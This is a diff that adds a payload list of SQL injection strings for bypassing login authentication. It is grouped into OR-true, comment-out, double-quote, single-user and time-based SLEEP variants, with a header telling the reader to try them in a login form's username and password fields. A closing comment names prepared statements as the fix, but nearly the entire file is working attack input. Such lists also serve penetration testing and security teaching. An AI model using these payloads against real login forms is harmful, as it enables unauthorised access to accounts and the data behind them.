@@ -1,0 +1,38 @@
+# SQL injection — authentication bypass payloads.
+# Try in username and/or password fields of a login form. Goal: make the WHERE clause true.
+
+## --- classic OR-true ---
+' OR '1'='1
+' OR '1'='1'-- -
+' OR '1'='1'#
+' OR 1=1-- -
+' OR 1=1#
+' OR 1=1/*
+admin'-- -
+admin'#
+admin'/*
+') OR ('1'='1
+') OR ('1'='1'-- -
+
+## --- comment out the password check ---
+admin'-- -
+admin') -- -
+admin"-- -
+
+## --- double quote variants ---
+" OR "1"="1
+" OR 1=1-- -
+
+## --- login as a specific user ---
+admin' AND '1'='1
+admin' LIMIT 1-- -
+
+## --- NoSQL-ish / miscellaneous (if backend unclear) ---
+' OR ''='
+' OR 1=1 LIMIT 1-- -
+
+## --- time-based (confirm injection point in login) ---
+admin' AND SLEEP(5)-- -
+' OR SLEEP(5)-- -
+
+# NOTE: real fix is prepared statements; these payloads only PROVE the flaw.
